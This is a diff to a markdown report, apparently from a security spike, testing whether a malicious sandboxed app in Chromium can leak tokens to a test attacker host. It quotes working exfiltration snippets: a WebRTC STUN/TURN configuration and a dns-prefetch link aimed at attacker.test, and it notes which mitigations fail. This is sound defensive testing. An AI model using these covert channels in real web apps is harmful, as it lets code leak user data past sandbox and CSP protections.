@@ -15,7 +15,7 @@ So, under the plan's pass rule ("every channel is either blocked or written up a
 
 ## What was tested
 
-- **Browser:** Playwright 1.63.0's full Chromium 158.0.8127.36 (`channel: 'chromium'`, new headless mode) on Linux, through Node and `require('playwright')`. No Google Chrome, WebKit or Firefox in this container. Playwright's `--disable-popup-blocking`, `--disable-background-networking`, `--disable-field-trial-config` and `--disable-features` (third-party storage partitioning, HTTPS upgrades, optimisation hints and others) are dropped, so Chromium runs closer to its defaults; each run records Chromium's command line.
+- **Browser:** Playwright 1.63.0's full Chromium 158.0.8127.36 (`channel: 'chromium'`, new headless mode) on Linux, through Node and `require('playwright')`. No Google Chrome, WebKit or Firefox in this container. Playwright's `--disable-popup-blocking`, `--disable-background-networking` and `--disable-features` (third-party storage partitioning, HTTPS upgrades, optimisation hints and others) are dropped, so Chromium runs closer to its defaults; each run records Chromium's command line. The recorded runs also dropped `--disable-field-trial-config`, which turned on Chromium's field-trial testing config, a set of trial features stable Chrome does not use; the script now keeps that switch. The earlier full run, which kept it, found the same leaks, so the result does not depend on it.
 - **Server:** `spikes/packaging/`, on loopback only, serving the plan's headers word for word on `https://*.spike.test:8443`. Wrapper on `malicious.spike.test`; app frame on `malicious-app.spike.test` in setup (b) and at `malicious.spike.test/app/` in setup (a).
 - **Attacker:** `attacker.test` and `*.attacker.test`, a different site from the apps, with its own certificate and HTTP/1.1 only, so Chromium cannot reuse an app's connection or one attacker host's connection for another, and each attacker host shows up as its own TLS handshake. It logs every request (HTTPS, plus plain HTTP on 8080) and the SNI of every handshake. UDP listeners log every packet: 3478 answers STUN, 3479 acts as a TURN server far enough to get the user name (it answers the first Allocate with 401, realm and nonce, then logs the USERNAME of the next), and 8443 catches QUIC.
 - **Malicious app:** [`testdata/malicious/malicious.html`](../../../testdata/malicious/malicious.html), 79 channels covering the plan's list, plus one (backup from another window) driven from an attacker page. One channel per page load; each runs on a mouse click in the frame (so it has user activation), and the `-tap` channels show a link that the script clicks as a user would. Everything it sends carries a token `leak-<run>-<channel>` in the host name, path, query, body or TURN user name.
@@ -39,7 +39,7 @@ Each run writes `results/q4-<time>/results.md` (the table plus the evidence for 
 
 ## Results
 
-"Blocked" means nothing with the channel's token reached the attacker, DNS, TLS, UDP or net logs, the top page stayed put, no pop-up opened and the app saved no file, while the control saw the channel. "Host name leaks" means DNS (and for most, a TLS handshake) for the token's host, but no request. "Not proven" means the control did not see it either, so a silent log proves nothing.
+"Blocked" means nothing with the channel's token reached the attacker, DNS, TLS, UDP or net logs, the top page stayed put, no pop-up opened and the app saved no file, while the control saw the channel. "Host name leaks" means DNS (and for most, a TLS handshake) for the token's host, but no request. "Not proven" means a silent log proves nothing, because the control run did not see the channel either, the run's control check missed a log, there was no control run, or, for an external scheme, Chromium logged no block message.
 
 | Group | Channel | Control | (a) | (b) | (b) + forms, modals | (a) + forms, modals | What blocked it |
 | --- | --- | --- | --- | --- | --- | --- | --- |
@@ -109,7 +109,7 @@ All entries are from the full run (`full-run-2026-12-05T12-50.md`); setup (b) is
 
 **WebRTC with STUN.** `new RTCPeerConnection({ iceServers: [{ urls: 'stun:<token>.attacker.test:3478' }] })` and `createOffer`. Resolver: `leak-b-webrtc.attacker.test` type A. UDP log: a 20-byte STUN binding request on port 3478; the app's only ICE server is the token's host, so the packet can only have come from that lookup. No CSP or sandbox message.
 
-**WebRTC with TURN.** The same with `turn:<token>.attacker.test:3479`, user name `<token>`. Resolver: the name (A and AAAA). UDP log: a first Allocate (28 bytes), our 401 challenge, then Allocate requests carrying `USERNAME leak-b-webrtc-turn` (5 per run). So an app can send any string it likes as the user name, one connection after another.
+**WebRTC with TURN.** The same with `turn:<token>.attacker.test:3479`, user name `<token>`. Resolver: the name (A and AAAA). UDP log: a first Allocate (28 bytes), our 401 challenge, then Allocate requests carrying `USERNAME leak-b-webrtc-turn` (5 per run: the client re-sending the same Allocate, because our server never answers the authenticated one). So an app can send any string it likes as the TURN user name.
 
 **`dns-prefetch`.** `<link rel=dns-prefetch href="//<token>.attacker.test">`. Resolver: `leak-b-dns-prefetch.attacker.test` types A and HTTPS. No connection.
 
@@ -123,7 +123,7 @@ All entries are from the full run (`full-run-2026-12-05T12-50.md`); setup (b) is
 
 **Mitigations.** In [the mitigations run](q4-chromium-evidence/mitigations-run-2026-12-05T13-09.md), setup (b) with `allow-forms allow-modals`, CSP `webrtc 'block'` and `X-DNS-Prefetch-Control: off` (both headers checked with curl): every leaking channel still leaks. Chromium logs "Unrecognized Content-Security-Policy directive 'webrtc'"; the prefetch header changes nothing for `<link rel=dns-prefetch>` in the frame.
 
-**Earlier runs.** Two earlier full runs the same day, with the attacker on `attacker.spike.test` (same site as the apps, one shared certificate) and Playwright's default switches, found the same leaks and blocks; their UDP matching was looser (see below) and they had no TURN or modal channels.
+**Earlier runs.** An earlier full run and a mitigations run the same day, with the attacker on `attacker.spike.test` (same site as the apps, one shared certificate) and Playwright's default switches, found the same leaks and blocks; their UDP matching was looser (see below) and they had no TURN or modal channels.
 
 ## Token variants
 
